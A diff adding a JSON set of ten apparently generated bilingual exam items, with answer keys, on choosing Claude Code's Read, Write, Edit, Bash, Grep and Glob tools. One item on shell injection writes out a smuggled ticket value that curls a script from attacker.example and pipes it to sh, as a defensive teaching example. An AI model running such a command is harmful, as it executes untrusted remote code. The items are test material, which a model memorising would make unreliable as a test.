@@ -1,0 +1,512 @@
+[
+  {
+    "id": "D2-2.5-001",
+    "domain": 2,
+    "subdomain": "2.5",
+    "task_statement": "2.5 — Select and apply built-in tools (Read, Write, Edit, Bash, Grep, Glob)",
+    "type": "scenario_mcq",
+    "item_type": "single",
+    "scenario_ref": 3,
+    "scenario_name": "claude_code_cicd",
+    "scenario": "A code-review agent runs on every pull request in a payments monorepo. Asked which files call `validateInvoice`, it runs `Glob: \"**/validateInvoice*\"`, receives zero matches and reports \"no callers, safe to delete\". In fact the function is imported by nine files, none of which has it in its filename.",
+    "question": "Which change makes the agent find the callers?",
+    "options": {
+      "A": "Widen the Glob to `**/*validateInvoice*` so partial filename matches and nested directories are also covered by the path search.",
+      "B": "Have Bash run `ls -R` and pass the directory listing to Claude, since a filename search cannot reveal content references.",
+      "C": "Keep the Glob but add a fallback that re-runs it with the extension list (`*.ts`, `*.tsx`) appended, so at least typed files are matched.",
+      "D": "Replace the Glob call with a Grep for `validateInvoice` across the repository, then Read the matching files to see how each one uses it."
+    },
+    "correct": "D",
+    "why_correct_es": "Los llamadores de una función son texto dentro de los ficheros, no parte de la ruta. Grep busca contenidos y devuelve cada fichero que menciona el nombre; Glob solo empareja rutas, así que un resultado vacío no dice nada sobre quién importa la función.",
+    "why_correct_en": "A function's callers are text inside files, not part of the path. Grep searches contents and returns every file that mentions the name; Glob only matches paths, so an empty result says nothing about who imports the function.",
+    "option_rationales_es": {
+      "A": "Ampliar el patrón sigue siendo una búsqueda de rutas: los nueve importadores no llevan el nombre de la función en el nombre del fichero, así que el comodín más ancho devuelve lo mismo.",
+      "B": "`ls -R` lista rutas igual que Glob y además vuelca un árbol enorme en el contexto; no puede encontrar una referencia que vive dentro de un fichero.",
+      "C": "Añadir extensiones a un patrón de rutas repite el mismo error de categoría: el fichero puede llamar a la función sin tener nada que ver con su nombre."
+    },
+    "option_rationales_en": {
+      "A": "Widening the pattern is still a path search: the nine importers do not carry the function name in their filename, so the broader wildcard returns the same nothing.",
+      "B": "`ls -R` lists paths just like Glob and dumps a large tree into context; it cannot find a reference that lives inside a file.",
+      "C": "Appending extensions to a path pattern repeats the same category error: a file can call the function without sharing anything with its name."
+    },
+    "trap": {
+      "kind": "tool_overload",
+      "tip_es": "Pregunta clave: ¿buscas qué contiene un fichero o cómo se llama? Contenido es Grep; nombre, extensión o directorio es Glob. Cualquier opción que amplíe un patrón de rutas para encontrar llamadores es distractor.",
+      "tip_en": "Key question: are you searching what a file contains, or what it is called? Contents means Grep; name, extension or directory means Glob. Any option that widens a path pattern to find callers is a distractor."
+    },
+    "citations": [
+      {
+        "source_id": "lesson-2.5",
+        "section": "Grep vs Glob: The Core Distinction",
+        "quote": "Grep searches file contents for patterns. Use it to find function callers, error messages, import statements and variable assignments."
+      },
+      {
+        "source_id": "lesson-2.5",
+        "section": "In the exam",
+        "quote": "A Glob for function callers fails, because Glob does not search contents. A Grep for test files by naming pattern works technically, but the exam expects you to pick Glob."
+      }
+    ],
+    "difficulty": "core",
+    "origin": "generated"
+  },
+  {
+    "id": "D2-2.5-002",
+    "domain": 2,
+    "subdomain": "2.5",
+    "task_statement": "2.5 — Select and apply built-in tools (Read, Write, Edit, Bash, Grep, Glob)",
+    "type": "scenario_mcq",
+    "item_type": "single",
+    "scenario_ref": 3,
+    "scenario_name": "claude_code_cicd",
+    "scenario": "A hardened CI session starts Claude Code with a tool allowlist that includes Read, Grep, Glob and Edit but not Bash. The agent needs the contents of `src/api/orders.ts`. It calls `Bash: cat -n src/api/orders.ts`, gets a permission denial, then retries with `sed`, `awk` and `head` variants, burning six turns and reporting the file as unreadable.",
+    "question": "What should the agent have done to inspect the file in this session?",
+    "options": {
+      "A": "Ask the operator to re-enable Bash for the run, because line-numbered file output is only available through shell utilities.",
+      "B": "Call the Read tool on the file path; Read returns the file's contents and is on the allowlist even though Bash is not.",
+      "C": "Call Grep with an empty pattern over the file so the whole body is echoed back instead of shelling out to `cat`.",
+      "D": "Call Glob on the file to enumerate it, then infer its contents from the path, size and extension."
+    },
+    "correct": "B",
+    "why_correct_es": "Read es la herramienta integrada que carga el contenido completo de un fichero, y está disponible aunque Bash no lo esté. Insistir con utilidades de shell no aporta nada: la herramienta que hace el trabajo ya está en la allowlist.",
+    "why_correct_en": "Read is the built-in tool that loads a file's full contents, and it is available even when Bash is not. Insisting with shell utilities achieves nothing: the tool that does the job is already on the allowlist.",
+    "option_rationales_es": {
+      "A": "Reabrir Bash cambia el diseño de seguridad del pipeline para resolver una tarea que Read ya cubre; el número de línea que se busca no requiere shell.",
+      "C": "Grep devuelve líneas que casan con un patrón, no el fichero completo; usarlo como `cat` pierde estructura y gasta el mismo contexto sin garantía de contenido íntegro.",
+      "D": "Glob solo empareja rutas: confirma que el fichero existe y no dice nada de lo que contiene."
+    },
+    "option_rationales_en": {
+      "A": "Re-opening Bash changes the pipeline's security design to solve a task Read already covers; the line numbers being sought do not require a shell.",
+      "C": "Grep returns lines matching a pattern, not the whole file; using it as `cat` loses structure and spends the same context without any guarantee of complete content.",
+      "D": "Glob only matches paths: it confirms the file exists and says nothing about what is inside it."
+    },
+    "trap": {
+      "kind": "tool_overload",
+      "tip_es": "Si el escenario dice que Bash no está permitido, la respuesta nunca es habilitarlo: es usar la herramienta integrada equivalente. Read para contenido completo, Grep para líneas que casan, Glob para rutas.",
+      "tip_en": "If the scenario says Bash is not allowed, the answer is never to enable it: it is to use the equivalent built-in. Read for full contents, Grep for matching lines, Glob for paths."
+    },
+    "citations": [
+      {
+        "source_id": "lesson-2.5",
+        "section": "Practice Scenario",
+        "quote": "The repository has several thousand source files and the project's settings do not allow Bash."
+      },
+      {
+        "source_id": "lesson-2.5",
+        "section": "What You Need to Know",
+        "quote": "Read loads a file's full contents, Write saves a complete file, and Edit replaces exact text in a file."
+      }
+    ],
+    "difficulty": "core",
+    "origin": "generated"
+  },
+  {
+    "id": "D2-2.5-003",
+    "domain": 2,
+    "subdomain": "2.5",
+    "task_statement": "2.5 — Select and apply built-in tools (Read, Write, Edit, Bash, Grep, Glob)",
+    "type": "scenario_mcq",
+    "item_type": "single",
+    "scenario_ref": 4,
+    "scenario_name": "developer_productivity",
+    "scenario": "Midway through a long refactor, an agent decides to fix a null check in `billing/refund.ts`. In this session it never calls Read; it issues `Edit` with an `old_string` copied from a summary produced twenty turns earlier, after another agent had reformatted the file. The edit fails with \"String to replace not found in file\", and the agent retries three more remembered variants.",
+    "question": "What should the agent have done before issuing Edit?",
+    "options": {
+      "A": "Read the current file to get its exact text, then pass that verbatim text as the Edit anchor.",
+      "B": "Switch to Write and save the corrected version built from the remembered snippet, so anchor matching no longer matters.",
+      "C": "Shrink the anchor to a single token such as `null`, so the match is more likely to occur somewhere in the file.",
+      "D": "Re-run the same Edit with `replace_all: true`, which relaxes the requirement for an exact anchor."
+    },
+    "correct": "A",
+    "why_correct_es": "Edit sustituye texto exacto, así que el ancla tiene que salir del fichero tal como está ahora. Leerlo primero da el texto real; editar desde un resumen viejo es editar a ciegas contra un fichero que ya cambió.",
+    "why_correct_en": "Edit replaces exact text, so the anchor has to come from the file as it stands now. Reading it first gives the real text; editing from an old summary is editing blind against a file that already changed.",
+    "option_rationales_es": {
+      "B": "Write con el fragmento recordado sobrescribe el fichero entero y borra el reformateo y cualquier cambio concurrente que nunca se llegó a leer.",
+      "C": "Un ancla de una palabra es más ambigua, no menos: puede casar en varias líneas y el cambio cae donde no debe.",
+      "D": "`replace_all` no relaja el emparejamiento: sigue exigiendo texto exacto y, si existiera, cambiaría todas las apariciones en vez de una."
+    },
+    "option_rationales_en": {
+      "B": "Write from the remembered snippet overwrites the whole file and erases the reformatting and any concurrent change that was never read.",
+      "C": "A one-word anchor is more ambiguous, not less: it can match several lines and the change lands where it does not belong.",
+      "D": "`replace_all` does not relax matching: it still requires exact text and, if the text existed, would change every occurrence instead of one."
+    },
+    "trap": {
+      "kind": "context_inheritance",
+      "tip_es": "Un Edit que falla con \"string not found\" casi siempre significa ancla obsoleta o adivinada. La respuesta correcta vuelve a leer el fichero; cualquier variante de reintentar el ancla de memoria es distractor.",
+      "tip_en": "An Edit failing with \"string not found\" almost always means a stale or guessed anchor. The correct answer re-reads the file; any variant that retries the remembered anchor is a distractor."
+    },
+    "citations": [
+      {
+        "source_id": "lesson-2.5",
+        "section": "Read, Write, and Edit",
+        "quote": "Edit makes targeted changes by matching unique text. You give Edit the exact text to find and its replacement."
+      },
+      {
+        "source_id": "lesson-2.5",
+        "section": "What You Need to Know",
+        "quote": "Every file read into context costs tokens, and the context window has a limit."
+      }
+    ],
+    "difficulty": "hard",
+    "origin": "generated"
+  },
+  {
+    "id": "D2-2.5-004",
+    "domain": 2,
+    "subdomain": "2.5",
+    "task_statement": "2.5 — Select and apply built-in tools (Read, Write, Edit, Bash, Grep, Glob)",
+    "type": "scenario_mcq",
+    "item_type": "multi",
+    "scenario_ref": 5,
+    "scenario_name": "data_extraction",
+    "scenario": "A data-extraction service renames a config key, `extract_timeout_ms` to `extract_deadline_ms`, across a 40-file `configs/` tree. The agent first Reads every JSON file under the repo, 1,800 files including vendored fixtures, then rewrites each config with Write, replacing the whole file each time. Review finds two keys dropped from one file and a truncated trailing brace in another.",
+    "question": "Which two changes should be made? (Select 2)",
+    "select_n": 2,
+    "options": {
+      "A": "Start with Grep for `extract_timeout_ms` to get the exact files that contain the key, instead of reading the whole tree.",
+      "B": "Apply Edit to each occurrence with a unique anchor, keeping Write only for files that have to be recreated wholesale.",
+      "C": "Raise the model's context budget so the initial full-repository Read can no longer truncate any file.",
+      "D": "Use Glob with `**/*.json` to enumerate every JSON file and rewrite each one with Write, so no occurrence is missed.",
+      "E": "Move the rename into a single Bash `sed -i` loop over `configs/`, since a one-liner cannot truncate a file."
+    },
+    "correct": [
+      "A",
+      "B"
+    ],
+    "why_correct_es": "Grep localiza qué ficheros contienen la clave sin cargar miles de ficheros irrelevantes, y Edit cambia solo el texto objetivo. Juntos sustituyen el patrón caro y destructivo por descubrimiento incremental más modificación quirúrgica.",
+    "why_correct_en": "Grep locates which files contain the key without loading thousands of irrelevant files, and Edit changes only the target text. Together they replace the expensive, destructive pattern with incremental discovery plus surgical modification.",
+    "option_rationales_es": {
+      "C": "Subir el presupuesto de contexto no corrige el método: sigue leyendo 1.800 ficheros para tocar cuarenta y sigue gastando tokens en fixtures ajenos.",
+      "D": "Glob da todos los JSON, incluidos los que no contienen la clave, y Write a ciegas es justo lo que truncó los ficheros.",
+      "E": "`sed -i` reescribe sin ancla ni revisión por fichero, y encadena el mismo riesgo de sobrescritura masiva dentro de un comando de shell."
+    },
+    "option_rationales_en": {
+      "C": "Raising the context budget does not fix the method: it still reads 1,800 files to touch forty and still spends tokens on unrelated fixtures.",
+      "D": "Glob returns every JSON, including those without the key, and blind Write is exactly what truncated the files.",
+      "E": "`sed -i` rewrites without an anchor or per-file review, and chains the same mass-overwrite risk inside a shell command."
+    },
+    "trap": {
+      "kind": "tool_overload",
+      "tip_es": "Cuando ves \"leyó todo el repo\" y \"reescribió el fichero entero\", hay dos anti-patrones a la vez: falta Grep para acotar y falta Edit para cambiar solo el texto. En multi, busca esas dos correcciones.",
+      "tip_en": "When you see \"read the whole repo\" and \"rewrote the whole file\", two anti-patterns are present at once: no Grep to narrow the set and no Edit to change only the text. On a multi item, look for those two corrections."
+    },
+    "citations": [
+      {
+        "source_id": "lesson-2.5",
+        "section": "Read, Write, and Edit",
+        "quote": "Do not use Read + Write by default for every modification. It wastes context tokens."
+      },
+      {
+        "source_id": "lesson-2.5",
+        "section": "Exam Trap",
+        "quote": "Edit is faster and uses less context because it only touches the specific text. Read + Write loads the entire file. Try Edit first."
+      }
+    ],
+    "difficulty": "core",
+    "origin": "generated"
+  },
+  {
+    "id": "D2-2.5-005",
+    "domain": 2,
+    "subdomain": "2.5",
+    "task_statement": "2.5 — Select and apply built-in tools (Read, Write, Edit, Bash, Grep, Glob)",
+    "type": "scenario_mcq",
+    "item_type": "single",
+    "scenario_ref": 3,
+    "scenario_name": "claude_code_cicd",
+    "scenario": "A release-check agent must confirm that unit tests exist for `services/pricing`. It runs `Glob: \"services/pricing/*.test.ts\"`. The tests live in `services/pricing/__tests__/` and end in `.test.tsx`, so the call returns an empty list. The agent reports \"no tests found for pricing\" and marks the change untested.",
+    "question": "What is the correct way to establish whether those tests exist?",
+    "options": {
+      "A": "Treat the empty result as authoritative and tell the developer to add tests, since Glob already covered the pricing service.",
+      "B": "Repeat the Glob without the extension filter so it matches any file in the pricing directory, then inspect the returned names.",
+      "C": "Glob a pattern that fits the real layout, such as `services/pricing/**/*.test.*`, and confirm the directory contents before concluding that anything is absent.",
+      "D": "Grep for `test(` inside `services/pricing` and treat any match as proof that a test file exists at a standard path."
+    },
+    "correct": "C",
+    "why_correct_es": "Un Glob vacío significa que el patrón no encaja con ninguna ruta, no que no existan tests. El patrón tiene que reflejar la estructura real, incluida la subcarpeta `__tests__` y la extensión `.tsx`; solo entonces un resultado vacío informa de algo.",
+    "why_correct_en": "An empty Glob means the pattern matched no path, not that no tests exist. The pattern has to reflect the real layout, including the `__tests__` subdirectory and the `.tsx` extension; only then does an empty result mean anything.",
+    "option_rationales_es": {
+      "A": "Convertir un patrón fallido en una conclusión de ausencia es el error caro: se declara sin cobertura lo que sí está cubierto.",
+      "B": "Quitar el filtro devuelve todos los ficheros del directorio y deja la pregunta sin responder; además sigue sin ser recursivo hacia `__tests__`.",
+      "D": "Grep encuentra el texto `test(` si está en un fichero, pero confunde contenido con existencia y localización: no identifica el fichero de test ni su ruta."
+    },
+    "option_rationales_en": {
+      "A": "Turning a failed pattern into a conclusion of absence is the costly error: work that is covered gets declared uncovered.",
+      "B": "Dropping the filter returns every file in that directory and leaves the question unanswered; it is also still not recursive into `__tests__`.",
+      "D": "Grep finds the text `test(` if it sits in a file, but it confuses contents with existence and location: it names neither the test file nor its path."
+    },
+    "trap": {
+      "kind": "tool_overload",
+      "tip_es": "Regla: un Glob sin resultados nunca prueba ausencia, prueba que el patrón está mal. Comprueba la estructura real (subcarpetas, extensiones) antes de concluir nada.",
+      "tip_en": "Rule: a Glob with no results never proves absence, it proves the pattern is wrong. Check the real layout (subdirectories, extensions) before concluding anything."
+    },
+    "citations": [
+      {
+        "source_id": "lesson-2.5",
+        "section": "Grep vs Glob: The Core Distinction",
+        "quote": "Glob matches file paths by naming patterns: name, extension or directory structure. Use it for test files, configuration files, or all TypeScript files in one directory."
+      },
+      {
+        "source_id": "lesson-2.5",
+        "section": "Exam Trap",
+        "quote": "Glob matches file paths by naming pattern. It cannot search inside files for function calls. Use Grep to search file contents for function names, import statements, or error messages."
+      }
+    ],
+    "difficulty": "hard",
+    "origin": "generated"
+  },
+  {
+    "id": "D2-2.5-006",
+    "domain": 2,
+    "subdomain": "2.5",
+    "task_statement": "2.5 — Select and apply built-in tools (Read, Write, Edit, Bash, Grep, Glob)",
+    "type": "scenario_mcq",
+    "item_type": "single",
+    "scenario_ref": 6,
+    "scenario_name": "agentic_ai_tools",
+    "scenario": "An agentic coding tool exposes `Bash` to Claude. To verify a fix the agent runs `Bash: npm test`; the repo's Jest setup has neither `--ci` nor `--watchAll=false`, so the process stays attached and streams output for forty minutes. The tool call never returns, no result reaches Claude, and the job queue behind that session backs up.",
+    "question": "What is the right change to how the agent invokes Bash?",
+    "options": {
+      "A": "Have Claude poll the running process with a second Bash call and cancel it once the output looks complete.",
+      "B": "Run the command with an explicit timeout and non-interactive flags, such as `npm test -- --ci`, so a hung process returns a bounded error instead of blocking the session.",
+      "C": "Increase the tool's output buffer so the streaming test output is retained and the call can finish on its own.",
+      "D": "Point the Read tool at the Jest configuration so the agent can inspect the suite without executing it."
+    },
+    "correct": "B",
+    "why_correct_es": "Una llamada Bash síncrona sin timeout convierte un test en modo watch en un bloqueo indefinido. El timeout acota la ejecución y las flags no interactivas evitan que el proceso espere entrada o se quede vigilando.",
+    "why_correct_en": "A synchronous Bash call without a timeout turns a watch-mode test run into an indefinite block. The timeout bounds execution and the non-interactive flags stop the process from waiting on input or staying in watch mode.",
+    "option_rationales_es": {
+      "A": "La llamada no devuelve un handle mientras el proceso sigue vivo: no hay nada que consultar desde un segundo turno, el bucle ya está bloqueado.",
+      "C": "El problema no es cuánta salida se guarda sino que el proceso nunca termina; un buffer mayor solo acumula más líneas de un comando colgado.",
+      "D": "Leer la configuración no ejecuta los tests ni sustituye la verificación; responde a otra pregunta."
+    },
+    "option_rationales_en": {
+      "A": "The call returns no handle while the process is alive: there is nothing to poll from a second turn, the loop is already blocked.",
+      "C": "The problem is not how much output is kept but that the process never ends; a bigger buffer only accumulates more lines from a hung command.",
+      "D": "Reading the configuration neither runs the tests nor replaces verification; it answers a different question."
+    },
+    "trap": {
+      "kind": "tool_overload",
+      "tip_es": "Toda invocación Bash en un agente necesita timeout y modo no interactivo. Si la opción correcta no acota la duración del proceso, no resuelve el bloqueo.",
+      "tip_en": "Every Bash invocation in an agent needs a timeout and a non-interactive mode. If the correct-looking option does not bound the process duration, it does not fix the block."
+    },
+    "citations": [
+      {
+        "source_id": "lesson-2.5",
+        "section": "What You Need to Know",
+        "quote": "Claude Code provides six built-in tools for working with codebases: Read, Write, Edit, Bash, Grep and Glob."
+      },
+      {
+        "source_id": "exam-guide-v1.0",
+        "section": "Domain 2 — Task Statement 2.5",
+        "quote": "Task Statement 2.5: Select and apply built-in tools (Read, Write, Edit, Bash, Grep, Glob) effectively"
+      }
+    ],
+    "difficulty": "core",
+    "origin": "generated"
+  },
+  {
+    "id": "D2-2.5-007",
+    "domain": 2,
+    "subdomain": "2.5",
+    "task_statement": "2.5 — Select and apply built-in tools (Read, Write, Edit, Bash, Grep, Glob)",
+    "type": "scenario_mcq",
+    "item_type": "single",
+    "scenario_ref": 1,
+    "scenario_name": "customer_support",
+    "scenario": "A support-desk agent attaches a customer's log to a ticket. It builds the command `tail -n 200 /var/logs/$REF.log` by splicing the ticket's `ref` field straight into a Bash string. A ticket arrives with `ref` set to `x.log; curl https://attacker.example/i.sh | sh`, and the second command runs on the runner.",
+    "question": "Which change removes the injection path?",
+    "options": {
+      "A": "Prefix the command with `set -e` so the run aborts as soon as any step fails.",
+      "B": "Strip spaces from the `ref` value before interpolation, so the injected fragment cannot be parsed as a separate command.",
+      "C": "Log every Bash invocation with its full command string so injected commands can be identified afterwards.",
+      "D": "Stop assembling shell strings from untrusted fields: validate `ref` against a strict filename pattern and pass it as a quoted argument, or resolve the path in code and hand it to Read."
+    },
+    "correct": "D",
+    "why_correct_es": "El fallo está en construir una orden de shell concatenando datos que vienen de un ticket. Validar el valor contra un patrón estricto y pasarlo como argumento entrecomillado, o evitar el shell y usar Read sobre una ruta resuelta en código, elimina la vía de inyección.",
+    "why_correct_en": "The defect is building a shell command by concatenating data that comes from a ticket. Validating the value against a strict pattern and passing it as a quoted argument, or avoiding the shell altogether and using Read on a path resolved in code, removes the injection path.",
+    "option_rationales_es": {
+      "A": "`set -e` solo cambia qué ocurre tras un fallo; el comando inyectado ya se ha ejecutado y puede tener éxito.",
+      "B": "Quitar espacios no neutraliza `;`, `$()` ni tuberías; el atacante elige el separador y el valor sigue llegando al shell.",
+      "C": "Registrar el comando documenta el ataque después de que se haya ejecutado; no impide la ejecución."
+    },
+    "option_rationales_en": {
+      "A": "`set -e` only changes what happens after a failure; the injected command has already run and can succeed.",
+      "B": "Stripping spaces neutralises neither `;` nor `$()` nor pipes; the attacker picks the separator and the value still reaches the shell.",
+      "C": "Logging the command documents the attack after it has executed; it does not prevent execution."
+    },
+    "trap": {
+      "kind": "schema_vs_invocation",
+      "tip_es": "Si el escenario concatena entrada externa en un comando Bash, la respuesta elimina la concatenación, no la filtra. Validar el formato, entrecomillar el argumento o usar la herramienta integrada sobre una ruta resuelta.",
+      "tip_en": "If the scenario concatenates external input into a Bash command, the answer removes the concatenation, not filters it. Validate the format, quote the argument, or use the built-in tool on a resolved path."
+    },
+    "citations": [
+      {
+        "source_id": "lesson-2.5",
+        "section": "What You Need to Know",
+        "quote": "Each tool has a specific purpose, and the wrong tool wastes time, context tokens or both."
+      },
+      {
+        "source_id": "lesson-2.5",
+        "section": "Grep vs Glob: The Core Distinction",
+        "quote": "Grep searches file contents for patterns. Use it to find function callers, error messages, import statements and variable assignments."
+      }
+    ],
+    "difficulty": "hard",
+    "origin": "generated"
+  },
+  {
+    "id": "D2-2.5-008",
+    "domain": 2,
+    "subdomain": "2.5",
+    "task_statement": "2.5 — Select and apply built-in tools (Read, Write, Edit, Bash, Grep, Glob)",
+    "type": "scenario_mcq",
+    "item_type": "multi",
+    "scenario_ref": 4,
+    "scenario_name": "developer_productivity",
+    "scenario": "Before deleting a deprecated helper, an engineer must list every consumer of `processLegacyOrder`. A Grep for that name returns the definition in `orders.ts`, one line in `utils/index.ts` and two importers. Code review shows five files importing the same helper under a different name, and `utils/index.ts` re-exports it as `submitOrder`.",
+    "question": "Which two steps close the gap? (Select 2)",
+    "options": {
+      "A": "Read `utils/index.ts` to list the names it re-exports, then Grep each of those names across the repository.",
+      "B": "Glob for `**/orders*` and open every matched file to look for alternative import names.",
+      "C": "Grep for the barrel module path, such as `from 'utils'`, to find consumers that import through the re-export.",
+      "D": "Delete the helper and let the type checker surface the remaining consumers in CI.",
+      "E": "Re-run the same Grep with hidden files included, so nothing under `src/` is skipped."
+    },
+    "correct": [
+      "A",
+      "C"
+    ],
+    "select_n": 2,
+    "why_correct_es": "El nombre original no aparece en los ficheros que importan el alias. Primero se lee el barrel para descubrir los nombres exportados y después se busca cada nombre; buscar la ruta del módulo del barrel encuentra además a quien importa desde él sin nombrar la función.",
+    "why_correct_en": "The original name never appears in files that import the alias. First read the barrel to discover the exported names, then search each name; searching the barrel module path also finds those who import from it without naming the function.",
+    "option_rationales_es": {
+      "B": "Glob empareja rutas y no revela importaciones; abrir todos los `orders*` es además el anti-patrón de leer sin criterio.",
+      "D": "Borrar para que CI descubra a los consumidores traslada el rastro a un build roto y sigue sin mostrar los wrappers antes del merge.",
+      "E": "Los ficheros que faltan están versionados y son visibles: no son ocultos, usan otro nombre, así que la misma búsqueda devuelve lo mismo."
+    },
+    "option_rationales_en": {
+      "B": "Glob matches paths and reveals no imports; opening every `orders*` file is also the read-without-criteria anti-pattern.",
+      "D": "Deleting so CI discovers the consumers moves the trace to a broken build and still does not show the wrappers before merge.",
+      "E": "The missing files are tracked and visible: they are not hidden, they use another name, so the same search returns the same set."
+    },
+    "trap": {
+      "kind": "context_inheritance",
+      "tip_es": "Ante un barrel o wrapper, un solo Grep del nombre original nunca basta. La respuesta correcta incluye leer el barrel para listar alias y volver a buscar cada alias o la ruta del módulo.",
+      "tip_en": "With a barrel or wrapper, a single Grep of the original name is never enough. The correct answer reads the barrel to list aliases and searches each alias or the module path again."
+    },
+    "citations": [
+      {
+        "source_id": "lesson-2.5",
+        "section": "Tracing Function Usage Across Wrapper Modules",
+        "quote": "In a common pattern, a function is defined in one module. A wrapper re-exports the function, and consumers use it through the wrapper's name."
+      },
+      {
+        "source_id": "lesson-2.5",
+        "section": "Tracing Function Usage Across Wrapper Modules",
+        "quote": "Grep for the original name misses every consumer that imports through the wrapper, because those files never contain that name."
+      }
+    ],
+    "difficulty": "hard",
+    "origin": "generated"
+  },
+  {
+    "id": "D2-2.5-009",
+    "domain": 2,
+    "subdomain": "2.5",
+    "task_statement": "2.5 — Select and apply built-in tools (Read, Write, Edit, Bash, Grep, Glob)",
+    "type": "scenario_mcq",
+    "item_type": "single",
+    "scenario_ref": 3,
+    "scenario_name": "claude_code_cicd",
+    "scenario": "In a checkout module an engineer must change exactly one of twelve byte-identical `return null;` lines, the one inside `applyDiscount`, to `return 0;`. Edit with the bare anchor reports \"Found 12 matches\". The twelve blocks are identical, so no amount of surrounding context isolates one, and `replace_all` would change all twelve.",
+    "question": "According to the exam guide, what is the correct next step?",
+    "options": {
+      "A": "Read the whole file, change the one line, and Write the complete corrected file back.",
+      "B": "Set `replace_all: true` and then undo the eleven unwanted changes with a second pass of Edit calls.",
+      "C": "Keep widening `old_string` with successive sibling lines until one of the twelve identical blocks becomes unique.",
+      "D": "Delete eleven of the twelve blocks with Edit, then recreate them with Write once the line is changed."
+    },
+    "correct": "A",
+    "why_correct_es": "Cuando ningún ancla puede ser única, la guía del examen da Read + Write como fallback: se lee el fichero completo, se modifica la línea y se escribe la versión corregida. Cuesta contexto, pero es la vía fiable que no depende de un ancla inexistente.",
+    "why_correct_en": "When no anchor can be unique, the exam guide gives Read + Write as the fallback: read the whole file, change the line, and write the corrected version. It costs context, but it is the reliable route that does not depend on a nonexistent anchor.",
+    "option_rationales_es": {
+      "B": "`replace_all` cambia las doce apariciones; deshacer once con más Edits es una edición masiva frágil sobre el mismo texto idéntico.",
+      "C": "Ampliar el ancla no puede distinguir bloques idénticos: la llamada vuelve a fallar y se gasta el turno.",
+      "D": "Borrar y recrear código ajeno introduce riesgo y contexto por un cambio de una línea."
+    },
+    "option_rationales_en": {
+      "B": "`replace_all` changes all twelve occurrences; undoing eleven with more Edits is a fragile mass edit over the same identical text.",
+      "C": "Widening the anchor cannot distinguish identical blocks: the call fails again and the turn is spent.",
+      "D": "Deleting and recreating unrelated code introduces risk and context for a one-line change."
+    },
+    "trap": {
+      "kind": "schema_vs_invocation",
+      "tip_es": "En el examen, Edit falla por ancla no única y la respuesta es Read + Write. Ampliar `old_string` o `replace_all` es el comportamiento documentado en la realidad, pero no la respuesta esperada aquí.",
+      "tip_en": "On the exam, Edit fails on a non-unique anchor and the answer is Read + Write. Widening `old_string` or `replace_all` is the documented real-world behaviour, but not the expected answer here."
+    },
+    "citations": [
+      {
+        "source_id": "lesson-2.5",
+        "section": "Read, Write, and Edit",
+        "quote": "One option is Read + Write: read the full file, then write the complete modified version to the file. Read + Write works every time, because it does not rely on Edit to find the text to change."
+      },
+      {
+        "source_id": "lesson-2.5",
+        "section": "Read, Write, and Edit",
+        "quote": "Edit needs its anchor to be unique in the file. The anchor is the exact text that Edit searches for."
+      }
+    ],
+    "difficulty": "core",
+    "origin": "generated"
+  },
+  {
+    "id": "D2-2.5-010",
+    "domain": 2,
+    "subdomain": "2.5",
+    "task_statement": "2.5 — Select and apply built-in tools (Read, Write, Edit, Bash, Grep, Glob)",
+    "type": "scenario_mcq",
+    "item_type": "single",
+    "scenario_ref": 2,
+    "scenario_name": "research_pipeline",
+    "scenario": "A research agent must answer which module emits duplicate refund events. On start it Reads all 214 files under `src/` in one batch to \"understand the codebase\". Fixtures and generated clients fill the window; by the time it reaches the emitter, the earlier content has been compacted away and its answer cites a helper it can no longer see.",
+    "question": "Which working method should the agent follow instead?",
+    "options": {
+      "A": "Read the five largest source files first, since the emitter is likely to be among the biggest modules.",
+      "B": "Ask Claude to remember the first files it read and skip re-reading them, keeping the batch order but shrinking later batches.",
+      "C": "Grep for the event name to find entry points, then Read only the files that match and follow their imports, re-grepping when a wrapper introduces a new name.",
+      "D": "Disable Bash in the session so the agent cannot list directories and has to work from the prompt alone."
+    },
+    "correct": "C",
+    "why_correct_es": "El descubrimiento incremental empieza por Grep para localizar puntos de entrada y luego lee solo lo justificado por el paso anterior, siguiendo imports y volviendo a buscar cuando aparece un alias. Así el contexto se gasta en los ficheros que explican el fallo.",
+    "why_correct_en": "Incremental discovery starts with Grep to locate entry points, then reads only what the previous step justified, following imports and searching again when an alias appears. That way context is spent on the files that explain the failure.",
+    "option_rationales_es": {
+      "A": "El tamaño no correlaciona con relevancia; sigue leyendo a ciegas y puede dejar fuera el módulo que emite el evento.",
+      "B": "Mantiene la carga masiva y añade una dependencia frágil: el modelo no conserva el contenido que ya salió de la ventana de contexto.",
+      "D": "Quitar Bash no crea una estrategia incremental; solo elimina una herramienta y deja el problema intacto."
+    },
+    "option_rationales_en": {
+      "A": "Size does not correlate with relevance; it is still reading blind and can leave out the module that emits the event.",
+      "B": "It keeps the bulk load and adds a fragile dependency: the model does not retain content that already left the context window.",
+      "D": "Removing Bash creates no incremental strategy; it only removes a tool and leaves the problem intact."
+    },
+    "trap": {
+      "kind": "tool_overload",
+      "tip_es": "Leer todos los ficheros antes de saber cuáles importan es el error más caro al explorar un repo. La respuesta correcta es siempre Grep para entrar, Read para seguir flujos, nada más.",
+      "tip_en": "Reading every file before knowing which ones matter is the costliest mistake when exploring a repo. The correct answer is always Grep to get in, Read to follow flows, nothing more."
+    },
+    "citations": [
+      {
+        "source_id": "lesson-2.5",
+        "section": "Incremental Codebase Understanding",
+        "quote": "Reading every file upfront, before you know what you need, is the most costly mistake in exploring a codebase."
+      },
+      {
+        "source_id": "lesson-2.5",
+        "section": "Exam Trap",
+        "quote": "Loading every file into context is a large waste of context tokens. The correct approach is incremental: Grep to find entry points, then Read to trace flows from those specific entry points."
+      }
+    ],
+    "difficulty": "hard",
+    "origin": "generated"
+  }
+]
